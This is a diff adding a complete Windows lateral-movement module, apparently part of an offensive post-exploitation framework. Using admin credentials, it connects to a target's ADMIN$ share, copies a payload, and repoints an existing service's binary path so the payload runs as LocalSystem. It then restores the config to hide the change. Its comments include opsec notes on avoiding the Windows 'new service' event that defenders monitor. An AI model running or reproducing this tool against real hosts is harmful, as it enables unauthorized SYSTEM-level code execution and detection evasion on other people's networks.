@@ -1,0 +1,347 @@
+# svc_mod.cube - lateral movement: repoint an EXISTING service's binPath
+# (ChangeServiceConfigW), run it, restore the original. More discreet than
+# sc-create (no 7045 "new service" event): modifies a live configuration,
+# the payload runs as the service account (LocalSystem by default).
+#
+# Flow (all native FFI, zero fork):
+#   (0) host == "local": operate on THIS machine's SCM (wine/test mode;
+#       skips the SMB steps)
+#   (1) WNetAddConnection2W \\host\IPC$ + \\host\ADMIN$ with explicit creds
+#   (2) optional copy: local payload exe -> \\host\ADMIN$\Temp\<remote_name>
+#   (3) OpenSCManagerW(host) + OpenServiceW(SERVICE_ALL_ACCESS)
+#   (4) QueryServiceConfigW -> save original ImagePath (restored later)
+#   (5) ChangeServiceConfigW: new binPath = <cmd> (default:
+#       C:\Windows\System32\cmd.exe /c start "" <remote exe>)
+#   (6) StartServiceW (1053/1460 timeouts are EXPECTED with cmd-wrapped
+#       payloads: the detached child already runs in SYSTEM)
+#   (7) restore: ChangeServiceConfigW with the original binPath
+#   (8) cleanup=yes: WNetCancelConnection2W + DeleteFileW on the payload
+#
+# Opsec notes:
+#   - modifies an existing service config instead of creating one
+#     (no event 7045; config change visible under that service only)
+#   - prefer a DEMAND_START service that nobody watches; the module does
+#     NOT change starttype (SERVICE_NO_CHANGE), the service must be
+#     startable by the operator session
+#   - the original binPath IS restored in (7); on failure it prints the
+#     saved value for manual restore
+#
+# META name: svc_mod
+# META desc: lateral exec by repointing an existing service binPath (no 7045)
+# META platform: windows
+# META pack: lat
+# META arg: host "target host ('local' = this machine's SCM, test mode)" required
+# META arg: user "DOMAIN\\user with admin rights on the target, '-' = current token context" required
+# META arg: pass "account password, '-' with user='-'" required secret
+# META arg: service "existing service to repoint" required
+# META arg: payload "LOCAL payload path to copy (skipped when copy=no)" required
+# META arg: remote_name "file name given to the payload on the target" required
+# META arg: binpath "full binPath for the config (default: cmd /c start wrapper)"
+# META arg: copy "copy the payload to ADMIN$\\Temp" default=yes choices=yes,no
+# META arg: restore "restore the original binPath after the start" default=yes choices=yes,no
+# META arg: cleanup "drop payload + SMB sessions after the run" default=no choices=yes,no
+
+#import types
+
+lib("mpr.dll")
+extern("DWORD WNetAddConnection2W(NETRESOURCEW* lpNetResource, LPCWSTR lpPassword, LPCWSTR lpUserName, DWORD dwFlags)")
+extern("DWORD WNetCancelConnection2W(LPCWSTR lpName, DWORD dwFlags, BOOL fForce)")
+lib("kernel32.dll")
+extern("BOOL WINAPI CopyFileW(LPCWSTR lpExistingFileName, LPCWSTR lpNewFileName, BOOL bFailIfExists)")
+extern("BOOL WINAPI DeleteFileW(LPCWSTR lpFileName)")
+extern("LPWSTR WINAPI lstrcpynW(LPWSTR lpString1, LPCWSTR lpString2, int iMaxLength)")
+lib("advapi32.dll")
+extern("SC_HANDLE WINAPI OpenSCManagerW(LPCWSTR lpMachineName, LPCWSTR lpDatabaseName, DWORD dwDesiredAccess)")
+extern("SC_HANDLE WINAPI OpenServiceW(SC_HANDLE hSCManager, LPCWSTR lpServiceName, DWORD dwDesiredAccess)")
+extern("SC_HANDLE WINAPI CreateServiceW(SC_HANDLE hSCManager, LPCWSTR lpServiceName, LPCWSTR lpDisplayName, DWORD dwDesiredAccess, DWORD dwServiceType, DWORD dwStartType, DWORD dwErrorControl, LPCWSTR lpBinaryPathName, LPCWSTR lpLoadOrderGroup, LPDWORD lpdwTagId, LPCWSTR lpDependencies, LPCWSTR lpServiceStartName, LPCWSTR lpPassword)")
+extern("BOOL WINAPI QueryServiceConfigW(SC_HANDLE hService, QUERY_SERVICE_CONFIGW* lpServiceConfig, DWORD cbBufSize, DWORD* pcbBytesNeeded)")
+extern("BOOL WINAPI ChangeServiceConfigW(SC_HANDLE hService, DWORD dwServiceType, DWORD dwStartType, DWORD dwErrorControl, LPCWSTR lpBinaryPathName, LPCWSTR lpLoadOrderGroup, LPDWORD lpdwTagId, LPCWSTR lpDependencies, LPCWSTR lpServiceStartName, LPCWSTR lpPassword, LPCWSTR lpDisplayName)")
+extern("BOOL WINAPI StartServiceW(SC_HANDLE hService, DWORD dwNumServiceArgs, LPCWSTR* lpServiceArgVectors)")
+extern("BOOL WINAPI CloseServiceHandle(SC_HANDLE hSCObject)")
+
+struct("""
+NETRESOURCEW le pack=8:
+  dwScope u32
+  dwType u32
+  dwDisplayType u32
+  dwUsage u32
+  lpLocalName ptr
+  lpRemoteName ptr
+  lpComment ptr
+  lpProvider ptr
+""")
+
+struct("""
+QUERY_SERVICE_CONFIGW le pack=8:
+  dwServiceType u32
+  dwStartType u32
+  dwErrorControl u32
+  lpBinaryPathName ptr
+  lpLoadOrderGroup ptr
+  dwTagId u32
+  lpDependencies ptr
+  lpServiceStartName ptr
+  lpDisplayName ptr
+""")
+
+SC_MANAGER_ALL_ACCESS = 0xF003F
+SERVICE_ALL_ACCESS = 0xF01FF
+SERVICE_NO_CHANGE = -1
+QSC_BUF = 2048
+
+g_hscm = 0            # SCM handle (shared across module steps)
+g_hsvc = 0            # service handle
+g_orig_bin = ""       # original binPath (restored in step 7)
+
+
+def _wstr(s):
+    # utf16le bytes of a string in a fresh mem handle; raw ptr for FFI
+    w_b = enc.utf16lez(s)
+    w_m = mem.new(bytes.len(w_b) + 2)
+    mem.write(w_m, 0, w_b)
+    return mem.ptr(w_m)
+
+
+def _mount(host, share, user, passwd):
+    m_remote = "\\\\" + host + "\\" + share
+    m_nr = NETRESOURCEW.new()
+    NETRESOURCEW.dwScope(m_nr, 0)
+    if share == "IPC$":
+        NETRESOURCEW.dwType(m_nr, 0)
+    else:
+        NETRESOURCEW.dwType(m_nr, 1)
+    NETRESOURCEW.dwDisplayType(m_nr, 0)
+    NETRESOURCEW.dwUsage(m_nr, 0)
+    NETRESOURCEW.lpLocalName(m_nr, 0)
+    NETRESOURCEW.lpComment(m_nr, 0)
+    NETRESOURCEW.lpProvider(m_nr, 0)
+    NETRESOURCEW.lpRemoteName(m_nr, mem.ptr(_mt(m_remote)))
+    if user == "-":
+        m_pw_p = 0
+        m_u_p = 0             # NULL creds = current token context (kerberos/SSPI)
+    else:
+        m_pw_p = mem.ptr(_mt16(passwd))
+        m_u_p = mem.ptr(_mt16(user))
+    m_r = WNetAddConnection2W(mem.ptr(m_nr), m_pw_p, m_u_p, 0)
+    if istype(m_r, types.INT):
+        return m_r
+    return 6
+
+
+def _read_wstr(native_ptr):
+    # copy a native LPWSTR (SCM-owned buffer) into a mem handle, decode.
+    # No raw pointer is ever wrapped: lstrcpynW copies out of it.
+    r_buf = mem.new(2048)
+    lstrcpynW(mem.ptr(r_buf), native_ptr, 1024)
+    r_b = mem.read(r_buf, 0, 2046)
+    return enc.utf16lez_to_str(r_b)
+
+
+def _mt(s):
+    # utf8, zero-terminated buffer (not much used: kept for ANSI FFI)
+    mt_b = enc.utf8_bytes(s)
+    mt_m = mem.new(bytes.len(mt_b) + 1)
+    mem.write(mt_m, 0, mt_b)
+    return mt_m
+
+
+def _mt16(s):
+    m16_b = enc.utf16lez(s)
+    m16_m = mem.new(bytes.len(m16_b) + 2)
+    mem.write(m16_m, 0, m16_b)
+    return m16_m
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+    if args.count() < 6:
+        print("usage: svc_mod <host|local> <user> <pass> <service> <payload> <remote_name>")
+        print("       [binpath=...] [copy=yes|no] [restore=yes|no] [cleanup=yes|no]")
+        print("  example: svc_mod 10.5.10.10 CORP\\svc_admin 'Passw0rd!' SysMain C:\\p\\cuber.exe cuber_x.exe")
+        return 1
+
+    p_host = args.get(0)
+    p_user = args.get(1)
+    p_pass = args.get(2)
+    p_svc = args.get(3)
+    p_payload = args.get(4)
+    p_rname = args.get(5)
+    p_binpath = ""
+    p_copy = "yes"
+    p_restore = "yes"
+    p_cleanup = "no"
+    p_i = 6
+    while p_i < args.count():
+        p_a = args.get(p_i)
+        if text.startswith(p_a, "binpath="):
+            p_binpath = text.replace(p_a, "binpath=", "")
+        if text.startswith(p_a, "copy="):
+            p_copy = text.replace(p_a, "copy=", "")
+        if text.startswith(p_a, "restore="):
+            p_restore = text.replace(p_a, "restore=", "")
+        if text.startswith(p_a, "cleanup="):
+            p_cleanup = text.replace(p_a, "cleanup=", "")
+        p_i = p_i + 1
+
+    p_local = 0
+    if p_host == "local":
+        p_local = 1
+
+    p_dst_unc = "\\\\" + p_host + "\\ADMIN$\\Temp\\" + p_rname
+    p_dst_win = "C:\\Windows\\Temp\\" + p_rname
+    if p_binpath == "":
+        p_binpath = "C:\\Windows\\System32\\cmd.exe /c start \"\" " + p_dst_win
+
+    print("=== svc_mod: repoint an existing service (no 7045) ===")
+    print("  target service :", p_svc)
+    if p_local == 1:
+        print("  MODE: local SCM (test, SMB steps skipped)")
+    else:
+        print("  target host    :", p_host, " user=", p_user)
+    print("  payload        :", p_payload)
+    print("  remote dst     :", p_dst_unc, " (== ", p_dst_win, " )")
+    print("  new binPath    :", p_binpath)
+    print("")
+
+    # ---- (1) SMB sessions
+    if p_local == 0:
+        r1 = _mount(p_host, "IPC$", p_user, p_pass)
+        if r1 != 0:
+            print("[svc_mod] (1) IPC$ FAILED, WNet=", r1, " last_err=", ffi.last_err())
+            return 1
+        r1b = _mount(p_host, "ADMIN$", p_user, p_pass)
+        if r1b != 0:
+            print("[svc_mod] (1) ADMIN$ FAILED (admin local requis), err=", r1b)
+            return 1
+        print("[svc_mod] (1) SMB sessions OK")
+
+    # ---- (2) copy payload
+    if p_copy == "yes":
+        if p_local == 0:
+            r2 = CopyFileW(mem.ptr(_mt16(p_payload)), mem.ptr(_mt16(p_dst_unc)), 0)
+            if istype(r2, types.INT):
+                if r2 != 1:
+                    print("[svc_mod] (2) CopyFileW FAILED last_err=", ffi.last_err())
+                    return 1
+                print("[svc_mod] (2) payload copied -> ", p_dst_unc)
+        else:
+            print("[svc_mod] (2) local mode: no copy (payload expected at the binPath)")
+
+    # ---- (3) SCM + service handles
+    if p_local == 1:
+        g_hscm = OpenSCManagerW(0, 0, SC_MANAGER_ALL_ACCESS)
+    else:
+        g_hscm = OpenSCManagerW(mem.ptr(_mt16("\\\\" + p_host)), 0, SC_MANAGER_ALL_ACCESS)
+    if istype(g_hscm, types.INT):
+        if g_hscm == 0:
+            print("[svc_mod] (3) OpenSCManagerW FAILED last_err=", ffi.last_err())
+            return 1
+    else:
+        print("[svc_mod] (3) FFI fault")
+        return 1
+    g_hsvc = OpenServiceW(g_hscm, mem.ptr(_mt16(p_svc)), SERVICE_ALL_ACCESS)
+    if istype(g_hsvc, types.INT):
+        if g_hsvc != 0:
+            print("[svc_mod] (3) handles OK (service present)")
+        else:
+            print("[svc_mod] (3) OpenServiceW FAILED (service absent or access denied) last_err=", ffi.last_err())
+            CloseServiceHandle(g_hscm)
+            return 1
+    else:
+        print("[svc_mod] (3) FFI fault")
+        return 1
+
+    # ---- (4) save original binPath (restore material)
+    p_qbuf = mem.new(QSC_BUF)
+    p_need = mem.new(4)
+    r4 = QueryServiceConfigW(g_hsvc, mem.ptr(p_qbuf), QSC_BUF, mem.ptr(p_need))
+    if istype(r4, types.INT):
+        if r4 == 0:
+            print("[svc_mod] (4) QueryServiceConfigW wants ", mem.get_le(p_need, 0, 4), " bytes; buffer is small")
+            print("[svc_mod]     restore=no will skip the binPath rollback; abort")
+            CloseServiceHandle(g_hsvc)
+            CloseServiceHandle(g_hscm)
+            return 1
+        p_binptr = mem.get_le(p_qbuf, 16, 8)
+        g_orig_bin = _read_wstr(p_binptr)
+        print("[svc_mod] (4) original binPath: ", g_orig_bin)
+    else:
+        print("[svc_mod] (4) FFI fault Query")
+        CloseServiceHandle(g_hsvc)
+        CloseServiceHandle(g_hscm)
+        return 1
+
+    # ---- (5) ChangeServiceConfigW (11 native args, FFI cap 16)
+    r5 = ChangeServiceConfigW(g_hsvc, SERVICE_NO_CHANGE, SERVICE_NO_CHANGE,
+                              SERVICE_NO_CHANGE, mem.ptr(_mt16(p_binpath)),
+                              0, 0, 0, 0, 0, 0)
+    if istype(r5, types.INT):
+        if r5 == 1:
+            print("[svc_mod] (5) binPath repointed OK")
+        else:
+            print("[svc_mod] (5) ChangeServiceConfigW FAILED last_err=", ffi.last_err())
+            CloseServiceHandle(g_hsvc)
+            CloseServiceHandle(g_hscm)
+            return 1
+    else:
+        print("[svc_mod] (5) FFI fault Change")
+        CloseServiceHandle(g_hsvc)
+        CloseServiceHandle(g_hscm)
+        return 1
+
+    # ---- (6) start (1053 expected with cmd-wrapped detach)
+    r6 = StartServiceW(g_hsvc, 0, 0)
+    p_started = 0
+    if istype(r6, types.INT):
+        if r6 == 1:
+            print("[svc_mod] (6) StartService OK -> payload ran as the service account")
+            p_started = 1
+        else:
+            e6 = ffi.last_err()
+            if e6 == 1053:
+                print("[svc_mod] (6) 1053 dispatcher timeout: EXPECTED (detached child already runs)")
+                p_started = 1
+            else:
+                if e6 == 1460:
+                    print("[svc_mod] (6) 1460 dispatcher timeout: payload already fired")
+                    p_started = 1
+                else:
+                    print("[svc_mod] (6) StartService FAILED last_err=", e6)
+    else:
+        print("[svc_mod] (6) FFI fault Start")
+
+    # ---- (7) restore original binPath
+    if p_restore == "yes":
+        r7 = ChangeServiceConfigW(g_hsvc, SERVICE_NO_CHANGE, SERVICE_NO_CHANGE,
+                                  SERVICE_NO_CHANGE, mem.ptr(_mt16(g_orig_bin)),
+                                  0, 0, 0, 0, 0, 0)
+        if istype(r7, types.INT):
+            if r7 == 1:
+                print("[svc_mod] (7) original binPath restored (config clean)")
+            else:
+                print("[svc_mod] (7) RESTORE FAILED last_err=", ffi.last_err())
+                print("[svc_mod]     manual restore value: ", g_orig_bin)
+    else:
+        print("[svc_mod] (7) restore=no (binPath left pointing at the payload)")
+
+    # ---- (8) cleanup
+    if p_cleanup == "yes":
+        if p_local == 0:
+            DeleteFileW(mem.ptr(_mt16(p_dst_unc)))
+            WNetCancelConnection2W(mem.ptr(_mt16("\\\\" + p_host + "\\IPC$")), 0, 1)
+            WNetCancelConnection2W(mem.ptr(_mt16("\\\\" + p_host + "\\ADMIN$")), 0, 1)
+            print("[svc_mod] (8) payload dropped + SMB sessions closed")
+        else:
+            DeleteFileW(mem.ptr(_mt16(p_dst_win)))
+            print("[svc_mod] (8) local payload dropped")
+    CloseServiceHandle(g_hsvc)
+    CloseServiceHandle(g_hscm)
+    if p_started == 1:
+        print("=== svc_mod done (exec acquired via repointed service) ===")
+        print("___JSON___{\"type\":\"lat\",\"via\":\"svc_mod\",\"service\":\"" + p_svc
+              + "\",\"host\":\"" + p_host + "\",\"payload\":\"" + p_dst_win
+              + "\",\"restored\":\"" + p_restore + "\"}")
+        return 0
+    return 1
+
+main()
